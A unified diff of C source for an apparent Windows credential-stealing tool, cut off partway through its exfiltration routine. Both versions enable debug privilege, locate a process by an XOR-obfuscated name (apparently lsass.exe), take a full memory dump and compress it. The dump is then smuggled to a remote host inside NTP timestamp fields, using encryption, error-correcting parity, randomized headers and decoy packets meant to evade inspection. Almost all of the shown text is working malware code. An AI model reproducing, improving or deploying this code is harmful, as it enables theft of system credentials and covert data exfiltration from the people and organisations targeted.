@@ -14,687 +14,569 @@
 #include <time.h>
 
 #pragma comment(lib, "ws2_32.lib")
-#pragma comment(lib, "DbgHelp.lib")
 
-//
 // =======================
-//   CONFIGURATION BLOCK
+//   CONFIGURATION
 // =======================
-//
-// Stealth & FEC parameters optimized for ~4 days exfiltration:
-// - Only short sleeps (no long pauses) for high throughput.
-// - Fragment size, RC4 key, FEC block size, retransmit attempts.
-// - Short random delay between packets.
-//
-#define FRAGMENT_SIZE         16     // Bytes per data fragment
-#define RC4_KEY "MySecretKey"        // RC4 key (adjustable)
-#define BLOCK_SIZE            10     // Data fragments per FEC block
-#define MAX_RETRANS           5      // Max feedback cycles
-#define BASE_DELAY_MIN        5      // Min ms between packets
-#define BASE_DELAY_MAX       20     // Max ms between packets
-#define FEEDBACK_TIMEOUT   3000      // ms to wait for feedback
-#define SOCKET_RCVBUF_SIZE (1<<20)   // 1 MiB receive buffer
+#define FRAGMENT_DATA_SIZE  28      // bytes of data per NTP packet (32B payload - 4B seq header)
+#define PAYLOAD_SIZE        32      // total usable bytes in NTP timestamps (4 fields × 8B)
+#define BLOCK_K             16      // data fragments per FEC block
+#define BLOCK_M              5      // parity fragments per FEC block (31% overhead, handles 10% loss + retx)
+#define MAX_RETRANS          3      // max feedback/retransmit cycles
+#define BASE_DELAY_MIN       2      // min ms between packets (Shadow profile)
+#define BASE_DELAY_MAX       5      // max ms between packets
+#define FEEDBACK_TIMEOUT  5000      // ms to wait for feedback
+#define FEEDBACK_PORT      124      // port for retransmission feedback
+#define SOCKET_RCVBUF_SIZE (1<<20)
 
-// Utility macro for minimum
 #define MIN(a,b) (((a)<(b))?(a):(b))
 
-//
-// =========================
-//   GF(256) TABLES FOR RS
-// =========================
-//
-// These tables implement arithmetic in GF(256) for Reed–Solomon FEC.
-//
-static unsigned char gf_exp[512];
-static unsigned char gf_log[256];
+// =======================
+//   CHACHA20
+// =======================
+// Minimal inline implementation — RFC 8439
 
-//
-// =======================
-//   GLOBAL STATE
-// =======================
-//
-// A single non-blocking UDP socket for all NTP sends, plus
-// two RC4 state arrays (data vs. FEC) to prevent per-packet resets.
-//
-static SOCKET ntp_sock = INVALID_SOCKET;
-static unsigned char S_data[256], S_fec[256];
+static inline uint32_t rotl32(uint32_t v, int n) { return (v << n) | (v >> (32 - n)); }
 
-//
-// =======================
-//   FUNCTION PROTOTYPES
-// =======================
-void init_gf(void);
-unsigned char gf_mul(unsigned char a, unsigned char b);
-void rs_encode_block(const unsigned char *data, int k, unsigned char *parity, int m);
-void rc4_init(unsigned char *S, const unsigned char *key, int keylen);
-void rc4_crypt(unsigned char *S, const unsigned char *in, unsigned char *out, int len);
-BOOL EnableDebugPrivilege(void);
-wchar_t* ConvertToWideChar(const char* charStr);
-void DecodeString(const wchar_t *encoded, int key, wchar_t *decoded, size_t maxLen);
-DWORD GetTargetProcessPID(const wchar_t *targetProcessName);
-BOOL DumpProcessToMemory(DWORD pid, char **dumpBuffer, size_t *dumpSize);
-int CompressBuffer(const char *inputBuffer, size_t inputSize, char **compressedBuffer, size_t *compressedSize);
-void InitNtpSocket(void);
-void InitEncryptionContexts(void);
-void CreateNTPPacket(const unsigned char payload[8], unsigned char packet[48]);
-int SendNTPPacket(const char *target_ip, int target_port, const unsigned char payload[8]);
-int SendDecoyNTPPacket(const char *target_ip, int target_port);
-int SendCompressedDumpAsNTP(const char *target_ip, int target_port, const char *compressedData, size_t compressedSize);
-void ProcessRetransmissions(const char *target_ip, int target_port, const char *compressedData, size_t compressedSize, int total_fragments);
+#define QR(a,b,c,d) do { \
+    a += b; d ^= a; d = rotl32(d, 16); \
+    c += d; b ^= c; b = rotl32(b, 12); \
+    a += b; d ^= a; d = rotl32(d,  8); \
+    c += d; b ^= c; b = rotl32(b,  7); \
+} while(0)
 
-//
+static void chacha20_block(const uint32_t input[16], uint32_t output[16]) {
+    uint32_t x[16];
+    memcpy(x, input, 64);
+    for (int i = 0; i < 10; i++) {
+        QR(x[0],x[4],x[ 8],x[12]); QR(x[1],x[5],x[ 9],x[13]);
+        QR(x[2],x[6],x[10],x[14]); QR(x[3],x[7],x[11],x[15]);
+        QR(x[0],x[5],x[10],x[15]); QR(x[1],x[6],x[11],x[12]);
+        QR(x[2],x[7],x[ 8],x[13]); QR(x[3],x[4],x[ 9],x[14]);
+    }
+    for (int i = 0; i < 16; i++) output[i] = x[i] + input[i];
+}
+
+// Encrypt/decrypt buf in place. nonce = 12 bytes, counter starts at 0.
+static void chacha20_crypt(const uint8_t key[32], const uint8_t nonce[12],
+                           uint8_t *buf, size_t len) {
+    uint32_t state[16];
+    state[0] = 0x61707865; state[1] = 0x3320646e;
+    state[2] = 0x79622d32; state[3] = 0x6b206574;
+    memcpy(&state[4], key, 32);
+    state[12] = 0; // counter
+    memcpy(&state[13], nonce, 12);
+
+    size_t off = 0;
+    while (off < len) {
+        uint32_t ks[16];
+        chacha20_block(state, ks);
+        state[12]++;
+        size_t chunk = MIN(64, len - off);
+        uint8_t *kbytes = (uint8_t *)ks;
+        for (size_t i = 0; i < chunk; i++)
+            buf[off + i] ^= kbytes[i];
+        off += chunk;
+    }
+}
+
+// Build a 12-byte nonce from a 32-bit sequence number (zero-padded)
+static void seq_to_nonce(uint32_t seq, uint8_t nonce[12]) {
+    memset(nonce, 0, 12);
+    nonce[8]  = (seq >> 24) & 0xFF;
+    nonce[9]  = (seq >> 16) & 0xFF;
+    nonce[10] = (seq >> 8)  & 0xFF;
+    nonce[11] =  seq        & 0xFF;
+}
+
 // =======================
-//   INITIALIZE GF(256)
+//   GF(256) for RS FEC
 // =======================
-//
-// Build exponent/log tables using the primitive polynomial 0x11d.
-//
-void init_gf(void) {
-    unsigned char x = 1;
+static uint8_t gf_exp[512];
+static uint8_t gf_log[256];
+
+static void init_gf(void) {
+    uint8_t x = 1;
     for (int i = 0; i < 255; i++) {
         gf_exp[i] = x;
         gf_log[x] = i;
-        x <<= 1;
-        if (x & 0x100)
-            x ^= 0x11d;
+        x = (x << 1) ^ ((x & 0x80) ? 0x1d : 0);
     }
-    for (int i = 255; i < 512; i++) {
+    for (int i = 255; i < 512; i++)
         gf_exp[i] = gf_exp[i - 255];
-    }
 }
 
-//
-// =======================
-//   GF MULTIPLICATION
-// =======================
-//
-// Multiply two bytes in GF(256) via log/exp tables.
-//
-unsigned char gf_mul(unsigned char a, unsigned char b) {
+static uint8_t gf_mul(uint8_t a, uint8_t b) {
     if (a == 0 || b == 0) return 0;
-    int la = gf_log[a], lb = gf_log[b];
-    return gf_exp[(la + lb) % 255];
+    return gf_exp[(gf_log[a] + gf_log[b]) % 255];
 }
 
-//
 // =======================
-//   REED–SOLOMON ENCODER
+//   REED-SOLOMON ENCODER
 // =======================
-//
-// Given k data symbols, compute m parity symbols.
-//
-void rs_encode_block(const unsigned char *data, int k, unsigned char *parity, int m) {
+// Vandermonde RS: for each byte position in a fragment, encode k data symbols into m parity symbols.
+// parity[j] = sum_i( data[i] * alpha^(i*(j+1)) )
+static void rs_encode_byte_pos(const uint8_t *data_bytes, int k, uint8_t *parity_bytes, int m) {
     for (int j = 0; j < m; j++) {
-        parity[j] = 0;
+        parity_bytes[j] = 0;
         for (int i = 0; i < k; i++) {
-            unsigned char coef = gf_exp[(i * (j + 1)) % 255];
-            parity[j] ^= gf_mul(data[i], coef);
+            uint8_t coef = gf_exp[(i * (j + 1)) % 255];
+            parity_bytes[j] ^= gf_mul(data_bytes[i], coef);
         }
     }
 }
 
-//
-// =======================
-//   RC4 INITIALIZATION
-// =======================
-//
-// Key-scheduling algorithm (KSA).
-//
-void rc4_init(unsigned char *S, const unsigned char *key, int keylen) {
-    for (int i = 0; i < 256; i++) S[i] = (unsigned char)i;
-    int j = 0;
-    for (int i = 0; i < 256; i++) {
-        j = (j + S[i] + key[i % keylen]) & 0xFF;
-        unsigned char tmp = S[i];
-        S[i] = S[j];
-        S[j] = tmp;
+// Encode a full FEC block: k fragments of FRAGMENT_DATA_SIZE bytes → m parity fragments
+static void rs_encode_block(const uint8_t fragments[][FRAGMENT_DATA_SIZE], int k,
+                            uint8_t parity[][FRAGMENT_DATA_SIZE], int m) {
+    for (int b = 0; b < FRAGMENT_DATA_SIZE; b++) {
+        uint8_t col[BLOCK_K];
+        for (int i = 0; i < k; i++)
+            col[i] = fragments[i][b];
+        uint8_t par[BLOCK_M];
+        rs_encode_byte_pos(col, k, par, m);
+        for (int j = 0; j < m; j++)
+            parity[j][b] = par[j];
     }
 }
 
-//
 // =======================
-//   RC4 ENCRYPTION
+//   GLOBAL STATE
 // =======================
-//
-// Pseudo-random generation algorithm (PRGA).
-//
-void rc4_crypt(unsigned char *S, const unsigned char *in, unsigned char *out, int len) {
-    int i = 0, j = 0;
-    for (int k = 0; k < len; k++) {
-        i = (i + 1) & 0xFF;
-        j = (j + S[i]) & 0xFF;
-        unsigned char tmp = S[i];
-        S[i] = S[j];
-        S[j] = tmp;
-        unsigned char rnd = S[(S[i] + S[j]) & 0xFF];
-        out[k] = in[k] ^ rnd;
-    }
-}
+static SOCKET ntp_sock = INVALID_SOCKET;
+static uint8_t g_key[32]; // ChaCha20 256-bit PSK
 
-//
-// =========================================
-//   ENABLE DEBUG PRIVILEGE (INDIRECT SYSCALLS)
-// =========================================
-//
-// Dynamically load advapi32.dll and lookup token functions.
-//
-BOOL EnableDebugPrivilege(void) {
+// =======================
+//   PRIVILEGE ELEVATION
+// =======================
+static BOOL EnableDebugPrivilege(void) {
     HMODULE hAdv = LoadLibraryW(L"advapi32.dll");
     if (!hAdv) return FALSE;
-    typedef BOOL (WINAPI *pOpenProcessToken)(HANDLE, DWORD, PHANDLE);
-    typedef BOOL (WINAPI *pLookupPrivilegeValueW)(LPCWSTR, LPCWSTR, PLUID);
-    typedef BOOL (WINAPI *pAdjustTokenPrivileges)(HANDLE, BOOL, PTOKEN_PRIVILEGES, DWORD, PTOKEN_PRIVILEGES, PDWORD);
-    pOpenProcessToken OpenToken = (pOpenProcessToken)GetProcAddress(hAdv, "OpenProcessToken");
-    pLookupPrivilegeValueW LookupValue = (pLookupPrivilegeValueW)GetProcAddress(hAdv, "LookupPrivilegeValueW");
-    pAdjustTokenPrivileges AdjustToken = (pAdjustTokenPrivileges)GetProcAddress(hAdv, "AdjustTokenPrivileges");
-    if (!OpenToken || !LookupValue || !AdjustToken) { FreeLibrary(hAdv); return FALSE; }
-    HANDLE hToken; TOKEN_PRIVILEGES tp; LUID luid;
-    if (!OpenToken(GetCurrentProcess(), TOKEN_ADJUST_PRIVILEGES|TOKEN_QUERY, &hToken)) { FreeLibrary(hAdv); return FALSE; }
-    if (!LookupValue(NULL, SE_DEBUG_NAME, &luid)) { CloseHandle(hToken); FreeLibrary(hAdv); return FALSE; }
-    tp.PrivilegeCount=1; tp.Privileges[0].Luid=luid; tp.Privileges[0].Attributes=SE_PRIVILEGE_ENABLED;
-    if (!AdjustToken(hToken, FALSE, &tp, sizeof(tp), NULL, NULL)) { CloseHandle(hToken); FreeLibrary(hAdv); return FALSE; }
-    CloseHandle(hToken); FreeLibrary(hAdv); return TRUE;
+    typedef BOOL (WINAPI *pOPT)(HANDLE, DWORD, PHANDLE);
+    typedef BOOL (WINAPI *pLPV)(LPCWSTR, LPCWSTR, PLUID);
+    typedef BOOL (WINAPI *pATP)(HANDLE, BOOL, PTOKEN_PRIVILEGES, DWORD, PTOKEN_PRIVILEGES, PDWORD);
+    pOPT fOpen = (pOPT)GetProcAddress(hAdv, "OpenProcessToken");
+    pLPV fLookup = (pLPV)GetProcAddress(hAdv, "LookupPrivilegeValueW");
+    pATP fAdjust = (pATP)GetProcAddress(hAdv, "AdjustTokenPrivileges");
+    if (!fOpen || !fLookup || !fAdjust) { FreeLibrary(hAdv); return FALSE; }
+    HANDLE hTok; TOKEN_PRIVILEGES tp; LUID luid;
+    if (!fOpen(GetCurrentProcess(), TOKEN_ADJUST_PRIVILEGES|TOKEN_QUERY, &hTok))
+        { FreeLibrary(hAdv); return FALSE; }
+    if (!fLookup(NULL, SE_DEBUG_NAME, &luid))
+        { CloseHandle(hTok); FreeLibrary(hAdv); return FALSE; }
+    tp.PrivilegeCount = 1;
+    tp.Privileges[0].Luid = luid;
+    tp.Privileges[0].Attributes = SE_PRIVILEGE_ENABLED;
+    BOOL ok = fAdjust(hTok, FALSE, &tp, sizeof(tp), NULL, NULL);
+    CloseHandle(hTok);
+    FreeLibrary(hAdv);
+    return ok;
 }
 
-//
 // =======================
-//   UNICODE CONVERSION
+//   TARGET PROCESS
 // =======================
-//
-// ANSI → wide conversion for strings.
-//
-wchar_t* ConvertToWideChar(const char* str) {
-    int n = MultiByteToWideChar(CP_ACP, 0, str, -1, NULL, 0);
-    wchar_t *w = malloc(n*sizeof(wchar_t));
-    if (w) MultiByteToWideChar(CP_ACP, 0, str, -1, w, n);
-    return w;
+static void DecodeString(const wchar_t *enc, int key, wchar_t *dec, size_t maxLen) {
+    size_t i = 0;
+    while (enc[i] && i < maxLen - 1) { dec[i] = enc[i] ^ key; i++; }
+    dec[i] = L'\0';
 }
 
-//
-// =======================
-//   OBFUSCATED STRING DECODE
-// =======================
-//
-// XOR each wchar_t with a key to recover “lsass.exe”.
-//
-void DecodeString(const wchar_t *encoded, int key, wchar_t *decoded, size_t maxLen) {
-    size_t i=0;
-    while(encoded[i] && i<maxLen-1) {
-        decoded[i] = encoded[i]^key;
-        i++;
-    }
-    decoded[i]=L'\0';
-}
-
-//
-// =======================
-//   FIND TARGET PID
-// =======================
-//
-// Take a snapshot and walk processes to match name.
-//
-DWORD GetTargetProcessPID(const wchar_t *name) {
-    DWORD pid=0;
-    HANDLE hsnap=CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS,0);
-    if(hsnap==INVALID_HANDLE_VALUE) return 0;
-    PROCESSENTRY32W pe; pe.dwSize=sizeof(pe);
-    if(Process32FirstW(hsnap,&pe)){
+static DWORD GetTargetProcessPID(const wchar_t *name) {
+    DWORD pid = 0;
+    HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    if (snap == INVALID_HANDLE_VALUE) return 0;
+    PROCESSENTRY32W pe; pe.dwSize = sizeof(pe);
+    if (Process32FirstW(snap, &pe)) {
         do {
-            if(_wcsicmp(pe.szExeFile,name)==0){
-                pid=pe.th32ProcessID; break;
-            }
-        } while(Process32NextW(hsnap,&pe));
+            if (_wcsicmp(pe.szExeFile, name) == 0) { pid = pe.th32ProcessID; break; }
+        } while (Process32NextW(snap, &pe));
     }
-    CloseHandle(hsnap);
+    CloseHandle(snap);
     return pid;
 }
 
-//
 // =======================
 //   DUMP PROCESS MEMORY
 // =======================
-//
-// Dynamically load DbgHelp.dll, call MiniDumpWriteDump to a temp file,
-// then read it back into memory.
-//
-BOOL DumpProcessToMemory(DWORD pid, char **dumpBuf, size_t *dumpSize) {
-    HMODULE hDbg=LoadLibraryW(L"DbgHelp.dll");
-    if(!hDbg) return FALSE;
+static BOOL DumpProcessToMemory(DWORD pid, char **dumpBuf, size_t *dumpSize) {
+    HMODULE hDbg = LoadLibraryW(L"DbgHelp.dll");
+    if (!hDbg) return FALSE;
     typedef BOOL (WINAPI *MiniDumpFn)(HANDLE,DWORD,HANDLE,MINIDUMP_TYPE,
-                                      PMINIDUMP_EXCEPTION_INFORMATION,
-                                      PMINIDUMP_USER_STREAM_INFORMATION,
-                                      PMINIDUMP_CALLBACK_INFORMATION);
-    MiniDumpFn pMiniDump=(MiniDumpFn)GetProcAddress(hDbg,"MiniDumpWriteDump");
-    if(!pMiniDump){FreeLibrary(hDbg);return FALSE;}
-    HANDLE hProc=OpenProcess(PROCESS_QUERY_INFORMATION|PROCESS_VM_READ,
-                             FALSE,pid);
-    if(!hProc){FreeLibrary(hDbg);return FALSE;}
+        PMINIDUMP_EXCEPTION_INFORMATION,PMINIDUMP_USER_STREAM_INFORMATION,
+        PMINIDUMP_CALLBACK_INFORMATION);
+    MiniDumpFn pDump = (MiniDumpFn)GetProcAddress(hDbg, "MiniDumpWriteDump");
+    if (!pDump) { FreeLibrary(hDbg); return FALSE; }
+
+    HANDLE hProc = OpenProcess(PROCESS_QUERY_INFORMATION|PROCESS_VM_READ, FALSE, pid);
+    if (!hProc) { FreeLibrary(hDbg); return FALSE; }
+
     char tmpPath[MAX_PATH], tmpFile[MAX_PATH];
-    GetTempPathA(MAX_PATH,tmpPath);
-    sprintf(tmpFile,"%s\\dump_%u.dmp",tmpPath,GetCurrentProcessId());
-    HANDLE hf=CreateFileA(tmpFile,GENERIC_READ|GENERIC_WRITE,0,NULL,
-                         CREATE_ALWAYS,FILE_ATTRIBUTE_TEMPORARY,NULL);
-    if(hf==INVALID_HANDLE_VALUE){
-        CloseHandle(hProc);FreeLibrary(hDbg);return FALSE;
-    }
-    BOOL ok=pMiniDump(hProc,pid,hf,MiniDumpWithFullMemory,
-                     NULL,NULL,NULL);
-    if(!ok){
-        CloseHandle(hf);CloseHandle(hProc);
-        FreeLibrary(hDbg);DeleteFileA(tmpFile);
+    GetTempPathA(MAX_PATH, tmpPath);
+    sprintf(tmpFile, "%s\\~%u.tmp", tmpPath, GetCurrentProcessId());
+    HANDLE hf = CreateFileA(tmpFile, GENERIC_READ|GENERIC_WRITE, 0, NULL,
+                            CREATE_ALWAYS, FILE_ATTRIBUTE_TEMPORARY|FILE_FLAG_DELETE_ON_CLOSE, NULL);
+    if (hf == INVALID_HANDLE_VALUE) { CloseHandle(hProc); FreeLibrary(hDbg); return FALSE; }
+
+    // ponytail: MiniDumpWithDataSegs for smaller targeted dump; FullMemory if you need everything
+    BOOL ok = pDump(hProc, pid, hf, MiniDumpWithFullMemory, NULL, NULL, NULL);
+    if (!ok) {
+        CloseHandle(hf); CloseHandle(hProc); FreeLibrary(hDbg);
+        DeleteFileA(tmpFile);
         return FALSE;
     }
-    LARGE_INTEGER sz; GetFileSizeEx(hf,&sz);
-    *dumpSize=(size_t)sz.QuadPart;
-    *dumpBuf=malloc(*dumpSize);
-    SetFilePointer(hf,0,NULL,FILE_BEGIN);
-    DWORD r; ReadFile(hf,*dumpBuf,(DWORD)*dumpSize,&r,NULL);
-    CloseHandle(hf);CloseHandle(hProc);
-    FreeLibrary(hDbg);DeleteFileA(tmpFile);
-    return (r==(DWORD)*dumpSize);
+    LARGE_INTEGER sz; GetFileSizeEx(hf, &sz);
+    *dumpSize = (size_t)sz.QuadPart;
+    *dumpBuf = malloc(*dumpSize);
+    if (!*dumpBuf) { CloseHandle(hf); CloseHandle(hProc); FreeLibrary(hDbg); return FALSE; }
+    SetFilePointer(hf, 0, NULL, FILE_BEGIN);
+    DWORD rd;
+    ReadFile(hf, *dumpBuf, (DWORD)*dumpSize, &rd, NULL);
+    CloseHandle(hf);
+    CloseHandle(hProc);
+    FreeLibrary(hDbg);
+    return (rd == (DWORD)*dumpSize);
 }
 
-//
 // =======================
-//   COMPRESS MEMORY DUMP
+//   COMPRESS
 // =======================
-//
-// Wrap zlib’s compress() to produce a compressed buffer.
-//
-int CompressBuffer(const char *inBuf, size_t inSz, char **outBuf, size_t *outSz) {
-    uLong bound=compressBound(inSz);
-    *outBuf=malloc(bound);
-    if(!*outBuf) return Z_MEM_ERROR;
-    int res=compress((Bytef*)*outBuf,&bound,(const Bytef*)inBuf,inSz);
-    if(res==Z_OK) *outSz=bound;
-    else free(*outBuf);
-    return res;
+static int CompressBuffer(const char *in, size_t inSz, char **out, size_t *outSz) {
+    uLong bound = compressBound(inSz);
+    *out = malloc(bound);
+    if (!*out) return Z_MEM_ERROR;
+    int r = compress((Bytef*)*out, &bound, (const Bytef*)in, inSz);
+    if (r == Z_OK) *outSz = bound;
+    else free(*out);
+    return r;
 }
 
-//
 // =======================
-//   INIT NTP SOCKET
+//   NTP SOCKET
 // =======================
-//
-// Create one non-blocking UDP socket for all NTP sends.
-//
-void InitNtpSocket(void) {
-    WSADATA w; WSAStartup(MAKEWORD(2,2),&w);
-    ntp_sock=socket(AF_INET,SOCK_DGRAM,IPPROTO_UDP);
-    u_long mode=1; ioctlsocket(ntp_sock,FIONIO,&mode);
+static void InitNtpSocket(void) {
+    WSADATA w; WSAStartup(MAKEWORD(2,2), &w);
+    ntp_sock = socket(AF_INET, SOCK_DGRAM, IPPROTO_UDP);
+    u_long mode = 1;
+    ioctlsocket(ntp_sock, FIONBIO, &mode);
 }
 
-//
 // =======================
-//   INIT RC4 CONTEXTS
+//   NTP PACKET BUILDING
 // =======================
-//
-// Pre-bootstrap two RC4 states to avoid fingerprint.
-//
-void InitEncryptionContexts(void) {
-    rc4_init(S_data,(const unsigned char*)RC4_KEY,strlen(RC4_KEY));
-    rc4_init(S_fec,(const unsigned char*)RC4_KEY,strlen(RC4_KEY));
+// We use all 4 timestamp fields (Reference, Originate, Receive, Transmit) = 32 bytes payload.
+// Layout: [NTP header 8 bytes][Ref ID 4 bytes][Ref TS 8B][Orig TS 8B][Recv TS 8B][Xmit TS 8B]
+// Payload bytes go into offsets 16..47 (the 4 timestamp fields).
+
+static void BuildNTPHeader(uint8_t pkt[48]) {
+    memset(pkt, 0, 48);
+    // LI=0, VN=3, Mode=3 (client)
+    pkt[0] = (0 << 6) | (3 << 3) | 3;
+    // Stratum 2-4
+    pkt[1] = (uint8_t)(2 + (rand() % 3));
+    // Poll 6-10
+    pkt[2] = (uint8_t)(6 + (rand() % 5));
+    // Precision -10..-20
+    pkt[3] = (uint8_t)(-(10 + (rand() % 11)) & 0xFF);
+    // Ref ID: occasionally randomize
+    if (rand() % 10 == 0)
+        for (int i = 0; i < 4; i++) pkt[12 + i] = rand() & 0xFF;
 }
 
-//
-// =======================
-//   CREATE NTP PACKET
-// =======================
-//
-// Build a compliant NTP header with randomized Stratum (2–4),
-// Poll (6–10), Precision (−10..−20) and occasional random
-// Reference Identifier. Then insert our 8-byte payload.
-//
-void CreateNTPPacket(const unsigned char payload[8], unsigned char packet[48]) {
-    // 0) LI=0, VN=3, Mode=3
-    unsigned char li=0, vn=3, mode=3;
-    packet[0] = (li<<6)|(vn<<3)|mode;
-
-    // 1) Randomize Stratum between 2..4
-    packet[1] = (unsigned char)(2 + (rand()%3));
-
-    // 2) Randomize Poll between 6..10
-    packet[2] = (unsigned char)(6 + (rand()%5));
-
-    // 3) Randomize Precision between −10..−20
-    int prec = -(10 + (rand()%11)); // −10..−20
-    packet[3] = (unsigned char)(prec & 0xFF);
-
-    // 4) Zero Root Delay + Root Dispersion
-    memset(packet+4, 0, 8);
-
-    // 5) Occasionally randomize Reference Identifier (1/10)
-    if(rand()%10 == 0) {
-        for(int i=0;i<4;i++) packet[12+i] = rand() & 0xFF;
-    } else {
-        memset(packet+12, 0, 4);
-    }
-
-    // 6) Zero out all timestamps before inserting payload
-    memset(packet+16, 0, 24);
-
-    // 7) Copy our 8-byte payload into Transmit Timestamp (offset 40)
-    memcpy(packet+40, payload, 8);
+// Pack 32 bytes of payload into the 4 timestamp fields (offsets 16-47)
+static void PackPayloadIntoNTP(uint8_t pkt[48], const uint8_t payload[PAYLOAD_SIZE]) {
+    memcpy(pkt + 16, payload, PAYLOAD_SIZE);
 }
 
-//
-// =======================
-//   SEND NTP PACKET
-// =======================
-//
-// Non-blocking send, no per-packet WSAStartup.
-//
-int SendNTPPacket(const char *target_ip, int target_port, const unsigned char payload[8]) {
+static int SendRawNTP(const char *ip, int port, const uint8_t pkt[48]) {
     struct sockaddr_in addr = {0};
     addr.sin_family = AF_INET;
-    addr.sin_port   = htons(target_port);
-    addr.sin_addr.s_addr = inet_addr(target_ip);
-    unsigned char packet[48];
-    CreateNTPPacket(payload, packet);
-    return sendto(ntp_sock, (char*)packet, 48, 0, (struct sockaddr*)&addr, sizeof(addr));
+    addr.sin_port = htons(port);
+    addr.sin_addr.s_addr = inet_addr(ip);
+    return sendto(ntp_sock, (const char*)pkt, 48, 0, (struct sockaddr*)&addr, sizeof(addr));
 }
 
-//
 // =======================
-//   SEND DECOY PACKET
+//   SEND DATA FRAGMENT
 // =======================
-//
-// Random jitter-only NTP packet to break DPI patterns.
-//
-int SendDecoyNTPPacket(const char *target_ip, int target_port) {
-    unsigned char payload[8];
-    unsigned int ts = (unsigned int)(time(NULL)+2208988800UL+(rand()%20));
-    for(int i=0;i<4;i++) payload[i] = (ts>>(24-8*i))&0xFF;
-    unsigned int frac = rand();
-    for(int i=0;i<4;i++) payload[4+i] = (frac>>(24-8*i))&0xFF;
-    if(SendNTPPacket(target_ip,target_port,payload)==SOCKET_ERROR){
-        printf("[!] Failed to send decoy packet.\n");
-        return -1;
-    }
-    return 0;
+// Payload layout (32 bytes):
+//   [0..3]   = sequence number (big-endian, plaintext — receiver needs it to build nonce)
+//   [4..31]  = encrypted fragment data (28 bytes, ChaCha20 with nonce=seq)
+
+static int SendDataFragment(const char *ip, int port, uint32_t seq,
+                            const uint8_t *fragData, int fragLen) {
+    uint8_t payload[PAYLOAD_SIZE] = {0};
+
+    // seq in plaintext (first 4 bytes)
+    payload[0] = (seq >> 24) & 0xFF;
+    payload[1] = (seq >> 16) & 0xFF;
+    payload[2] = (seq >> 8)  & 0xFF;
+    payload[3] =  seq        & 0xFF;
+
+    // copy fragment data into payload[4..31], zero-padded if short
+    int cpLen = MIN(fragLen, FRAGMENT_DATA_SIZE);
+    if (cpLen > 0) memcpy(payload + 4, fragData, cpLen);
+
+    // encrypt payload[4..31] with ChaCha20(key, nonce=seq)
+    uint8_t nonce[12];
+    seq_to_nonce(seq, nonce);
+    chacha20_crypt(g_key, nonce, payload + 4, FRAGMENT_DATA_SIZE);
+
+    uint8_t pkt[48];
+    BuildNTPHeader(pkt);
+    PackPayloadIntoNTP(pkt, payload);
+    return SendRawNTP(ip, port, pkt);
 }
 
-//
+// =======================
+//   SEND FEC FRAGMENT
+// =======================
+// FEC seq = 0x80000000 | (block_index * BLOCK_M + parity_index)
+// Same payload layout: [0..3] = fec_seq, [4..31] = encrypted parity data
+// Nonce for FEC uses the fec_seq directly (high bit set, no collision with data seqs)
+
+static int SendFECFragment(const char *ip, int port, uint32_t block_idx, uint32_t parity_idx,
+                           const uint8_t *parityData) {
+    uint32_t fec_seq = 0x80000000u | (block_idx * BLOCK_M + parity_idx);
+    uint8_t payload[PAYLOAD_SIZE] = {0};
+
+    payload[0] = (fec_seq >> 24) & 0xFF;
+    payload[1] = (fec_seq >> 16) & 0xFF;
+    payload[2] = (fec_seq >> 8)  & 0xFF;
+    payload[3] =  fec_seq        & 0xFF;
+
+    memcpy(payload + 4, parityData, FRAGMENT_DATA_SIZE);
+
+    uint8_t nonce[12];
+    seq_to_nonce(fec_seq, nonce);
+    chacha20_crypt(g_key, nonce, payload + 4, FRAGMENT_DATA_SIZE);
+
+    uint8_t pkt[48];
+    BuildNTPHeader(pkt);
+    PackPayloadIntoNTP(pkt, payload);
+    return SendRawNTP(ip, port, pkt);
+}
+
+// =======================
+//   SEND HEADER PACKET
+// =======================
+// Header: seq = 0xFFFFFFFF (reserved), payload[4..7] = total_fragments, payload[8..11] = total_size
+// Not encrypted (receiver needs it to bootstrap)
+
+static int SendHeader(const char *ip, int port, uint32_t totalFrags, uint32_t totalSize) {
+    uint8_t payload[PAYLOAD_SIZE] = {0};
+    // marker seq
+    payload[0] = payload[1] = payload[2] = payload[3] = 0xFF;
+    // total fragments
+    payload[4] = (totalFrags >> 24) & 0xFF;
+    payload[5] = (totalFrags >> 16) & 0xFF;
+    payload[6] = (totalFrags >> 8)  & 0xFF;
+    payload[7] =  totalFrags        & 0xFF;
+    // total compressed size
+    payload[8]  = (totalSize >> 24) & 0xFF;
+    payload[9]  = (totalSize >> 16) & 0xFF;
+    payload[10] = (totalSize >> 8)  & 0xFF;
+    payload[11] =  totalSize        & 0xFF;
+
+    uint8_t pkt[48];
+    BuildNTPHeader(pkt);
+    PackPayloadIntoNTP(pkt, payload);
+    return SendRawNTP(ip, port, pkt);
+}
+
 // =======================
 //   EXFILTRATION CORE
 // =======================
-//
-// 1) Header → fragment count + size
-// 2) Shuffle & send each data fragment
-// 3) Encrypt via RC4, hide in NTP
-// 4) Random decoys
-// 5) Short Sleep only
-// 6) FEC parity shards
-//
-int SendCompressedDumpAsNTP(const char *target_ip, int target_port,
-                            const char *compressedData, size_t compressedSize) {
-    int total_fragments = (int)((compressedSize + FRAGMENT_SIZE - 1) / FRAGMENT_SIZE);
+static int SendCompressedDump(const char *ip, int port,
+                              const char *data, size_t dataSize) {
+    int totalFrags = (int)((dataSize + FRAGMENT_DATA_SIZE - 1) / FRAGMENT_DATA_SIZE);
 
-    // -- send header
-    unsigned char header[8];
-    for(int i=0;i<4;i++) header[i]     = (total_fragments>>(24-8*i))&0xFF;
-    for(int i=0;i<4;i++) header[4+i] = ((unsigned int)compressedSize>>(24-8*i))&0xFF;
-    SendNTPPacket(target_ip,target_port,header);
-    printf("[+] Header sent: %d fragments, %zu bytes.\n", total_fragments,compressedSize);
+    // --- send header ---
+    SendHeader(ip, port, (uint32_t)totalFrags, (uint32_t)dataSize);
+    printf("[+] Header: %d fragments, %zu bytes.\n", totalFrags, dataSize);
+    Sleep(50);
 
-    // -- shuffle indices
-    int *indices = malloc(total_fragments*sizeof(int));
-    for(int i=0;i<total_fragments;i++) indices[i]=i;
-    for(int i=total_fragments-1;i>0;i--){
-        int j=rand()%(i+1);
-        int tmp=indices[i]; indices[i]=indices[j]; indices[j]=tmp;
+    // --- shuffle send order ---
+    int *order = malloc(totalFrags * sizeof(int));
+    for (int i = 0; i < totalFrags; i++) order[i] = i;
+    for (int i = totalFrags - 1; i > 0; i--) {
+        int j = rand() % (i + 1);
+        int t = order[i]; order[i] = order[j]; order[j] = t;
     }
 
-    // -- send data fragments
-    for(int k=0;k<total_fragments;k++){
-        int seq=indices[k];
-        unsigned char payload[8];
-
